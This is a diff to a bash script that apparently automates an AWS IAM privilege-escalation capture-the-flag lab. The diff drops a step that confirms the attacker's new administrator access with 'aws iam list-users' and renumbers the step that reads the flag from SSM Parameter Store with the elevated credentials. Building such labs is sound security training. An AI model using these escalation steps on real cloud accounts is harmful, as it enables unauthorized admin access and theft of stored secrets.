@@ -301,28 +301,14 @@ echo -e "${YELLOW}Waiting 15 seconds for IAM policy propagation...${NC}"
 sleep 15
 echo -e "${GREEN}✓ Policy propagated${NC}\n"
 
-# [EXPLOIT] Step 8: Verify administrator access using the starting user's now-elevated credentials
-echo -e "${YELLOW}Step 8: Verifying administrator access${NC}"
 use_starting_creds
 export AWS_REGION=$AWS_REGION
-echo "The automation attached AdministratorAccess to $STARTING_USER_NAME."
-echo "Attempting to list IAM users to confirm admin access..."
 echo ""
 
-show_cmd "Attacker (now admin)" "aws iam list-users --max-items 3 --output table"
-if aws iam list-users --max-items 3 --output table; then
-    echo -e "${GREEN}✓ Successfully listed IAM users!${NC}"
-    echo -e "${GREEN}✓ ADMIN ACCESS CONFIRMED${NC}"
-else
-    echo -e "${RED}✗ Failed to list users${NC}"
-    exit 1
-fi
-echo ""
-
-# [EXPLOIT] Step 9: Capture the CTF flag
+# [EXPLOIT] Step 8: Capture the CTF flag
 # The starting user now carries AdministratorAccess, which grants ssm:GetParameter.
 # Use the same starting-user credentials already in the environment — no credential switch.
-echo -e "${YELLOW}Step 9: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 8: Capturing CTF flag from SSM Parameter Store${NC}"
 echo "Reading flag with starting-user credentials (now carrying AdministratorAccess)..."
 echo ""
 
